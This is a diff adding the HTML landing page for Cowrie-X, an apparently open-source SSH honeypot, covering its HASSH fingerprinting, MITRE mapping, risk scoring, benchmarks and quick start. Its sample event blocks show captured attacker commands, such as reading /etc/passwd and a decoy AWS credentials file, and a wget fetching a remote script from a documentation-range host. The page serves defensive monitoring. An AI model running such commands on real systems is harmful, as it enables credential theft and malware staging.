@@ -1,0 +1,476 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Cowrie-X — standalone AsyncSSH honeypot with HASSH, MITRE ATT&amp;CK and risk scoring</title>
+  <meta name="description" content="Cowrie-X is an open-source, standalone AsyncSSH honeypot: HASSH fingerprinting, homoglyph-normalized MITRE ATT&amp;CK mapping, IsolationForest anomaly detection, 0-100 session risk scoring, SHA-256 payload quarantine and opt-in Telnet/HTTP/DNS traps.">
+  <meta name="theme-color" content="#F5F0E6">
+  <meta property="og:type" content="website">
+  <meta property="og:title" content="Cowrie-X — standalone AsyncSSH honeypot">
+  <meta property="og:description" content="They think they found a server. You get the transcript, the fingerprint, the payload hash and the risk score.">
+  <meta property="og:image" content="https://raw.githubusercontent.com/kontoldemon/meowowm/main/assets/cowrie-x-banner.png">
+  <meta name="twitter:card" content="summary_large_image">
+  <link rel="icon" type="image/png" href="assets/cowrie-x-logo.png">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Bricolage+Grotesque:opsz,wght@12..96,500;12..96,700;12..96,800&family=DM+Mono:wght@400;500&family=IBM+Plex+Sans:wght@400;500;600&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="styles.css">
+</head>
+<body>
+  <a class="skip-link" href="#main">Skip to content</a>
+
+  <header class="site-header">
+    <div class="wrap header-inner">
+      <a class="brand" href="#top" aria-label="Cowrie-X home">
+        <img class="brand-mark" src="assets/cowrie-x-logo.png" alt="" width="44" height="44">
+        <span class="brand-name">cowrie<i>-x</i></span>
+      </a>
+      <button class="nav-toggle" type="button" aria-expanded="false" aria-controls="site-nav">Menu</button>
+      <nav class="site-nav" id="site-nav" aria-label="Primary">
+        <a href="#capabilities">Capabilities</a>
+        <a href="#compare">Compare</a>
+        <a href="#benchmarks">Benchmarks</a>
+        <a href="#quickstart">Quick start</a>
+        <a href="https://github.com/kontoldemon/meowowm/blob/main/docs/INSTALLATION.md">Docs</a>
+        <a class="nav-out" href="https://github.com/kontoldemon/meowowm">GitHub</a>
+      </nav>
+    </div>
+  </header>
+
+  <main id="main">
+    <section class="hero" id="top">
+      <div class="wrap hero-grid">
+        <div class="hero-copy">
+          <p class="meta-line">open source <span aria-hidden="true">·</span> MIT <span aria-hidden="true">·</span> Python 3.11+ <span aria-hidden="true">·</span> AsyncSSH</p>
+          <h1>They think they found a server.<br><span class="ink-red">You get the transcript.</span></h1>
+          <p class="lede">Cowrie-X is a standalone SSH honeypot that fingerprints the client before login, maps every command to MITRE ATT&amp;CK, scores the session from 0 to 100, and writes plain JSONL you can read without a database.</p>
+          <div class="hero-actions">
+            <a class="btn btn-primary" href="#quickstart">Run it locally</a>
+            <a class="btn btn-ghost" href="https://github.com/kontoldemon/meowowm">Read the repo</a>
+          </div>
+          <dl class="hero-facts">
+            <div>
+              <dt>Protocols</dt>
+              <dd>SSH · SFTP · SCP · Telnet* · HTTP* · DNS*</dd>
+            </div>
+            <div>
+              <dt>Footprint</dt>
+              <dd>One process, zero external services</dd>
+            </div>
+            <div>
+              <dt>Signals</dt>
+              <dd>HASSH DNA · MITRE · risk 0–100 · ML</dd>
+            </div>
+          </dl>
+          <p class="fineprint">* optional Telnet, HTTP and UDP DNS traps ship disabled by default.</p>
+        </div>
+
+        <figure class="hero-art">
+          <div class="plate plate--offset">
+            <img src="assets/cowrie-x-demo.gif" width="1200" height="600" alt="Split-screen terminal demo: an SSH attacker session on one side and cowrie-x watch live events on the other.">
+          </div>
+          <figcaption>Real session capture: attacker shell beside <code>cowrie-x watch</code>.</figcaption>
+        </figure>
+      </div>
+    </section>
+
+    <section class="section" id="capabilities" aria-labelledby="capabilities-title">
+      <div class="wrap">
+        <div class="section-head">
+          <p class="kicker">what it does</p>
+          <h2 id="capabilities-title">A sensor that reads the attack while it happens</h2>
+          <p class="section-lede">Most honeypots stop at logging. Cowrie-X keeps the interaction realistic, then layers identity, technique mapping and risk on top of every event.</p>
+        </div>
+
+        <div class="features">
+          <article class="feature">
+            <div class="feature-copy">
+              <p class="feature-index">01 / shell</p>
+              <h3>A fake Linux box that answers properly</h3>
+              <p>94 Linux utilities across 189 aliases, backed by an in-memory VFS. File tools take real paths and flags; unknown or chained commands fall back to a deterministic mock or an optional API-key LLM.</p>
+              <p class="feature-note">Built-in profiles: Ubuntu cloud, Alpine container and IoT router personas.</p>
+            </div>
+            <div class="code">
+              <div class="code-head"><span class="code-label">ssh session</span></div>
+              <pre><code>root@prod-node-01:~# id
+uid=0(root) gid=0(root) groups=0(root)
+root@prod-node-01:~# head -n 2 /etc/passwd
+root:x:0:0:root:/root:/bin/bash
+root@prod-node-01:~# cat /root/.aws/credentials
+# HONEYTOKEN: Cowrie-X decoy credential file
+[default]
+aws_access_key_id = AKIAIOSFODNN7EXAMPLE</code></pre>
+            </div>
+          </article>
+
+          <article class="feature feature--flip">
+            <div class="feature-copy">
+              <p class="feature-index">02 / identity</p>
+              <h3>Fingerprinted before the password prompt</h3>
+              <p>Client KEXINIT algorithm lists become a HASSH fingerprint matched against a 33-signature client and botnet database, with an optional drop mode. Password, keyboard-interactive and public-key attempts are all logged; public keys include the SHA-256 fingerprint.</p>
+              <p class="feature-note">Realistic pacing rejects the first attempt and delays the banner 80 ms.</p>
+            </div>
+            <div class="code">
+              <div class="code-head"><span class="code-label">cowriex.client.kex</span></div>
+              <pre><code>{
+  "eventid": "cowriex.client.kex",
+  "hassh": "0aa516aa4b28cae900741cb9578e527e",
+  "hassh_algorithms": "sntrup761x25519-sha512@openssh.com,…",
+  "client_version": "SSH-2.0-OpenSSH_8.9"
+}</code></pre>
+            </div>
+          </article>
+
+          <article class="feature">
+            <div class="feature-copy">
+              <p class="feature-index">03 / risk</p>
+              <h3>Risk 0–100, backed by evidence</h3>
+              <p>Each MITRE technique counts once per session, weighted 5–30. Single low-stage events cap at 40, while honeytoken hits and critical techniques alert regardless. Unicode homoglyphs are normalized across 61 lookalike characters before 27 command patterns are matched.</p>
+              <p class="feature-note">A 16-feature IsolationForest flags statistical outliers at command #10, without overriding the rule-based score.</p>
+            </div>
+            <div class="code">
+              <div class="code-head"><span class="code-label">cowriex.command.input (abridged)</span></div>
+              <pre><code>{
+  "eventid": "cowriex.command.input",
+  "input": "wget http://198.51.100.9/x86.sh",
+  "risk_score": 35,
+  "mitre_techniques": ["T1021.004", "T1078", "T1105"],
+  "new_techniques": ["T1105"],
+  "high_risk": false,
+  "anomaly": { "anomaly_score": 6.6, "ml_anomaly": false }
+}</code></pre>
+            </div>
+          </article>
+
+          <article class="feature feature--flip">
+            <div class="feature-copy">
+              <p class="feature-index">04 / payloads</p>
+              <h3>Payloads become evidence, not executions</h3>
+              <p>SFTP and SCP uploads land in a SHA-256 quarantine (10 MB cap) and emit <code>file_upload</code>. Download URLs from <code>wget</code>, <code>curl</code> and <code>tftp</code> are logged as <code>file_download</code> events without being fetched. Nothing is ever run on the host.</p>
+              <p class="feature-note">Complex commands can route to an optional no-network Docker or gVisor sandbox.</p>
+            </div>
+            <div class="code">
+              <div class="code-head"><span class="code-label">cowriex.session.file_upload</span></div>
+              <pre><code>{
+  "eventid": "cowriex.session.file_upload",
+  "filename": "/tmp/dropper.sh",
+  "sha256": "d1b2…9f04",
+  "size": 28,
+  "outfile": "var/lib/cowrie-x/downloads/d1b2…9f04"
+}</code></pre>
+            </div>
+          </article>
+
+          <article class="feature">
+            <div class="feature-copy">
+              <p class="feature-index">05 / one timeline</p>
+              <h3>Every trap speaks the same language</h3>
+              <p>SSH, SFTP/SCP and optional Telnet, HTTP and UDP DNS traps share one event bus and risk scorer. Telnet gets the same VFS shell, the HTTP trap logs User-Agent and POST bodies, and DNS logs the query type while answering A records with your decoy IP.</p>
+              <p class="feature-note">Emit native <code>cowriex.*</code> events, or flip <code>output.format: cowrie</code> for drop-in Cowrie parsers. Wazuh, ELK and Splunk packs are included.</p>
+            </div>
+            <div class="code">
+              <div class="code-head"><span class="code-label">configs/cowrie-x.yaml (opt-in traps)</span></div>
+              <pre><code>protocols:
+  telnet:
+    enabled: true
+    port: 2323
+  http:
+    enabled: true
+    port: 8081
+  dns:
+    enabled: true
+    port: 5353
+    reply_ip: "10.0.0.4"</code></pre>
+            </div>
+          </article>
+
+          <article class="feature feature--flip">
+            <div class="feature-copy">
+              <p class="feature-index">06 / operations</p>
+              <h3>Boring to run, easy to read</h3>
+              <p>No Redis, no ClickHouse, no dashboard to babysit. One async Python process writes JSONL and per-session TTY logs. A strict test suite runs with warnings as errors on Python 3.11–3.13, and the container benchmark is reproducible in CI.</p>
+              <p class="feature-note">53 tests, 80%+ coverage, ruff and bandit gates in CI.</p>
+            </div>
+            <div class="code">
+              <div class="code-head"><span class="code-label">cli</span></div>
+              <pre><code>$ cowrie-x run -c configs/cowrie-x.yaml
+$ cowrie-x watch var/log/cowrie-x/events.jsonl --min-risk 30
+$ cowrie-x stats var/log/cowrie-x/events.jsonl
+$ cowrie-x replay var/log/cowrie-x/tty/&lt;id&gt;/tty.log --asciinema out.cast</code></pre>
+            </div>
+          </article>
+        </div>
+      </div>
+    </section>
+
+    <section class="section section--tint" id="compare" aria-labelledby="compare-title">
+      <div class="wrap">
+        <div class="section-head">
+          <p class="kicker">side by side</p>
+          <h2 id="compare-title">Cowrie-X vs. Classic Cowrie</h2>
+          <p class="section-lede">Classic Cowrie set the bar for SSH/Telnet honeypots. Cowrie-X keeps that interaction model and builds classification, scoring and zero-database triage into the sensor itself. It is an independent project, not a fork.</p>
+        </div>
+
+        <div class="table-scroll" role="region" aria-label="Cowrie-X and Classic Cowrie feature comparison" tabindex="0">
+          <table class="compare-table">
+            <thead>
+              <tr>
+                <th scope="col">Feature</th>
+                <th scope="col">Classic Cowrie</th>
+                <th scope="col" class="col-ours">Cowrie-X</th>
+              </tr>
+            </thead>
+            <tbody>
+              <tr>
+                <th scope="row">Runtime</th>
+                <td>Twisted (<code>twisted.conch</code>)</td>
+                <td class="col-ours">Modern <code>asyncio</code> + <code>asyncssh</code>, Python 3.11+</td>
+              </tr>
+              <tr>
+                <th scope="row">SSH interaction</th>
+                <td>Medium-interaction shell, SFTP, proxy mode</td>
+                <td class="col-ours">AsyncSSH shell, exec, SFTP &amp; SCP quarantine; password, keyboard-interactive and public-key SHA-256 capture</td>
+              </tr>
+              <tr>
+                <th scope="row">HASSH</th>
+                <td>Logs the raw HASSH hash</td>
+                <td class="col-ours">33-signature HASSH DNA classifier + optional auto-drop</td>
+              </tr>
+              <tr>
+                <th scope="row">MITRE ATT&amp;CK</th>
+                <td>External SIEM or post-processing</td>
+                <td class="col-ours">Built-in 22 techniques and 61-entry Unicode homoglyph normalization</td>
+              </tr>
+              <tr>
+                <th scope="row">Anomaly detection</th>
+                <td>Not built in</td>
+                <td class="col-ours">Persistent 16-feature IsolationForest</td>
+              </tr>
+              <tr>
+                <th scope="row">Session risk</th>
+                <td>Not built in</td>
+                <td class="col-ours">Evidence-based 0–100 score, deduplicated per technique, critical-TTP alerts</td>
+              </tr>
+              <tr>
+                <th scope="row">LLM shell</th>
+                <td>Experimental LLM backend</td>
+                <td class="col-ours">Optional API-key fallback (OpenAI-compatible, Gemini, litellm) with 8 s timeout and hourly budget</td>
+              </tr>
+              <tr>
+                <th scope="row">Protocol traps</th>
+                <td>SSH + Telnet</td>
+                <td class="col-ours">SSH + SFTP + opt-in Telnet, HTTP and UDP DNS traps</td>
+              </tr>
+              <tr>
+                <th scope="row">Simulated shell</th>
+                <td>Python command modules + custom commands</td>
+                <td class="col-ours">94 utilities / 189 aliases, VFS-backed file flags, deterministic mock or LLM fallback</td>
+              </tr>
+              <tr>
+                <th scope="row">CLI triage</th>
+                <td>Separate <code>playlog</code> utility</td>
+                <td class="col-ours">Built-in <code>watch</code>, <code>stats</code>, <code>replay --timed</code> and <code>--asciinema</code> export</td>
+              </tr>
+              <tr>
+                <th scope="row">Output</th>
+                <td>Native Cowrie JSONL</td>
+                <td class="col-ours">Native <code>cowriex</code> JSONL or <code>output.format: cowrie</code>, plus Wazuh, ELK and Splunk packs</td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+        <p class="table-hint">Scroll sideways for the full table.</p>
+      </div>
+    </section>
+
+    <section class="section section--ink" id="benchmarks" aria-labelledby="benchmarks-title">
+      <div class="wrap">
+        <div class="section-head">
+          <p class="kicker kicker--light">measured, not asserted</p>
+          <h2 id="benchmarks-title">Head-to-head on Linux Docker</h2>
+          <p class="section-lede">Measured on Ubuntu 24.04 LTS (Python 3.12) against <code>cowrie/cowrie:latest</code> using the repo's reproducible benchmark harness.</p>
+        </div>
+
+        <div class="bench-grid">
+          <figure class="bench-plate">
+            <img src="assets/cowrie-x-benchmark.png" width="1440" height="856" alt="Benchmark poster comparing Cowrie-X and Classic Cowrie on latency, startup, memory and in-sensor scoring throughput.">
+          </figure>
+          <div class="bench-results">
+            <div class="bench-stat">
+              <p class="bench-value">12.79 <span>ms</span></p>
+              <p class="bench-label">p95 session + <code>id</code> exec, 40 sessions</p>
+              <p class="bench-compare">Classic Cowrie: 48.17 ms · <strong>3.77x faster p95</strong></p>
+            </div>
+            <div class="bench-stat">
+              <p class="bench-value">497.2 <span>ms</span></p>
+              <p class="bench-label">cold container start to live SSH banner</p>
+              <p class="bench-compare">Classic Cowrie: 625.5 ms · <strong>1.26x faster boot</strong></p>
+            </div>
+            <div class="bench-stat">
+              <p class="bench-value">36.58 <span>MiB</span></p>
+              <p class="bench-label">idle container RAM</p>
+              <p class="bench-compare">Classic Cowrie: 46.38 MiB · <strong>21% lighter</strong></p>
+            </div>
+            <div class="bench-stat">
+              <p class="bench-value">36,422 <span>ev/s</span></p>
+              <p class="bench-label">in-sensor MITRE + risk scorer (27.5 µs per command)</p>
+              <p class="bench-compare">IsolationForest: 151.9 ev/s · <strong>built-in, no external SIEM</strong></p>
+            </div>
+          </div>
+        </div>
+
+        <p class="bench-note">The honest trade-off: once IsolationForest lazy-loads at command #10, container RSS rises to 105.3 MiB and 12-way concurrent bursts run at 54.8 sessions/sec with full ML and MITRE active, versus 166.7 sessions/sec of raw un-scored Twisted logging. If you want every score, that is what the extra memory buys.</p>
+        <p class="bench-links">
+          <a href="https://github.com/kontoldemon/meowowm/actions/workflows/benchmark.yml">Run the benchmark workflow</a>
+          <span aria-hidden="true">·</span>
+          <a href="https://github.com/kontoldemon/meowowm/actions/runs/50748999379">Verified run #50748999379</a>
+          <span aria-hidden="true">·</span>
+          <a href="https://github.com/kontoldemon/meowowm/blob/main/docs/BENCHMARKS.md">Methodology and raw numbers</a>
+        </p>
+      </div>
+    </section>
+
+    <section class="section" id="quickstart" aria-labelledby="quickstart-title">
+      <div class="wrap">
+        <div class="section-head">
+          <p class="kicker">quick start</p>
+          <h2 id="quickstart-title">Listening on :2222 before your coffee cools</h2>
+          <p class="section-lede">Python 3.11+ or Docker. No database, broker or cloud account required.</p>
+        </div>
+
+        <div class="quick-grid">
+          <div class="quick-steps">
+            <div class="step">
+              <h3><span class="step-num">1</span> Install and run locally</h3>
+              <div class="code">
+                <div class="code-head">
+                  <span class="code-label">bash</span>
+                  <button class="copy-btn" type="button" data-copy>copy</button>
+                </div>
+                <pre><code>git clone https://github.com/kontoldemon/meowowm.git
+cd meowowm
+pip install -e .
+cowrie-x run</code></pre>
+              </div>
+            </div>
+
+            <div class="step">
+              <h3><span class="step-num">2</span> Or bring it up with Docker</h3>
+              <div class="code">
+                <div class="code-head">
+                  <span class="code-label">bash</span>
+                  <button class="copy-btn" type="button" data-copy>copy</button>
+                </div>
+                <pre><code>docker compose up -d</code></pre>
+              </div>
+            </div>
+
+            <div class="step">
+              <h3><span class="step-num">3</span> Watch what arrives</h3>
+              <div class="code">
+                <div class="code-head">
+                  <span class="code-label">bash</span>
+                  <button class="copy-btn" type="button" data-copy>copy</button>
+                </div>
+                <pre><code>cowrie-x watch var/log/cowrie-x/events.jsonl --min-risk 30</code></pre>
+              </div>
+            </div>
+
+            <div class="step">
+              <h3><span class="step-num">4</span> Turn on extra traps when ready</h3>
+              <div class="code">
+                <div class="code-head">
+                  <span class="code-label">configs/cowrie-x.yaml</span>
+                  <button class="copy-btn" type="button" data-copy>copy</button>
+                </div>
+                <pre><code>protocols:
+  telnet:
+    enabled: true
+  http:
+    enabled: true
+  dns:
+    enabled: true
+    reply_ip: "10.0.0.4"</code></pre>
+              </div>
+            </div>
+          </div>
+
+          <aside class="quick-aside" aria-label="What Cowrie-X writes by default">
+            <h3>What you get on first run</h3>
+            <ul class="plain-list">
+              <li>An Ed25519 host key generated at <code>var/lib/cowrie-x/ssh_host_ed25519_key</code>.</li>
+              <li>An SSH + SFTP listener on <code>0.0.0.0:2222</code>.</li>
+              <li>JSONL events in <code>var/log/cowrie-x/events.jsonl</code>.</li>
+              <li>Timed TTY transcripts under <code>var/log/cowrie-x/tty/</code>.</li>
+              <li>SHA-256 quarantined uploads in <code>var/lib/cowrie-x/downloads/</code>.</li>
+            </ul>
+            <p class="aside-note">Before exposing a port, read the <a href="https://github.com/kontoldemon/meowowm/blob/main/docs/INSTALLATION.md">installation guide</a> and <a href="https://github.com/kontoldemon/meowowm/blob/main/SECURITY.md">security notes</a>.</p>
+          </aside>
+        </div>
+      </div>
+    </section>
+
+    <section class="section section--tint" id="docs" aria-labelledby="docs-title">
+      <div class="wrap">
+        <div class="section-head">
+          <p class="kicker">documentation</p>
+          <h2 id="docs-title">Read next</h2>
+        </div>
+        <div class="docs-grid">
+          <a class="doc-link" href="https://github.com/kontoldemon/meowowm/blob/main/docs/INSTALLATION.md">
+            <span class="doc-label">guide</span>
+            <h3>Installation</h3>
+            <p>Docker Compose, systemd service, port 22 to 2222 redirect and GeoIP2 setup.</p>
+          </a>
+          <a class="doc-link" href="https://github.com/kontoldemon/meowowm/blob/main/docs/CONFIGURATION.md">
+            <span class="doc-label">reference</span>
+            <h3>Configuration</h3>
+            <p>Full YAML schema, persona profiles, optional LLM keys and <code>COWRIEX_*</code> overrides.</p>
+          </a>
+          <a class="doc-link" href="https://github.com/kontoldemon/meowowm/blob/main/docs/BENCHMARKS.md">
+            <span class="doc-label">evidence</span>
+            <h3>Benchmarks</h3>
+            <p>Throughput, latency, memory and the side-by-side Docker harness against Classic Cowrie.</p>
+          </a>
+        </div>
+        <p class="docs-extra">
+          <a href="https://github.com/kontoldemon/meowowm">Source on GitHub</a>
+          <span aria-hidden="true">·</span>
+          <a href="https://github.com/kontoldemon/meowowm/blob/main/CONTRIBUTING.md">Contributing</a>
+          <span aria-hidden="true">·</span>
+          <a href="https://github.com/kontoldemon/meowowm/blob/main/SECURITY.md">Security policy</a>
+          <span aria-hidden="true">·</span>
+          <a href="https://github.com/kontoldemon/meowowm/actions/workflows/ci.yml">CI runs</a>
+        </p>
+      </div>
+    </section>
+  </main>
+
+  <footer class="site-footer">
+    <div class="wrap footer-grid">
+      <div class="footer-brand">
+        <div class="footer-stamp">
+          <img src="assets/cowrie-x-logo.png" alt="" width="52" height="52">
+        </div>
+        <div>
+          <p class="footer-name">cowrie<i>-x</i></p>
+          <p class="footer-tag">standalone asyncssh honeypot</p>
+        </div>
+      </div>
+      <div class="footer-links">
+        <a href="https://github.com/kontoldemon/meowowm">GitHub</a>
+        <a href="https://github.com/kontoldemon/meowowm/releases">Releases</a>
+        <a href="https://github.com/kontoldemon/meowowm/issues">Issues</a>
+        <a href="https://github.com/kontoldemon/meowowm/blob/main/LICENSE">MIT License</a>
+      </div>
+    </div>
+    <div class="wrap footer-legal">
+      <p>Cowrie-X is an independent, clean-room honeypot project and is not affiliated with the upstream Cowrie project. Use it only on networks you own or are authorised to test.</p>
+      <p>© 2026 Cowrie-X contributors</p>
+    </div>
+  </footer>
+
+  <script src="main.js" defer></script>
+</body>
+</html>
